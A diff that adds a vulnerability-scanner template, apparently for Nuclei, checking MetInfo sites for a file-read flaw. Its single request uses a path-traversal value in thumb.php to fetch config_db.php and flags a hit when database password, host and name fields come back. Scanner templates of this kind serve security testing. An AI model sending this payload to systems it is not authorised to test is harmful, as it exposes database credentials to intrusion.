@@ -1,0 +1,29 @@
+id: metinfo-file-read
+info:
+  name: 'metinfo-file-read'
+  author: xlens
+  severity: medium
+  reference:
+  - https://www.cnblogs.com/-qing-/p/10889467.html
+  tags: xlens-seed
+http:
+- method: GET
+  path:
+  - '{{BaseURL}}/include/thumb.php?dir=http/.....///.....///config/config_db.php'
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: body
+    words:
+    - con_db_pass
+  - type: word
+    part: body
+    words:
+    - con_db_host
+  - type: word
+    part: body
+    words:
+    - con_db_name
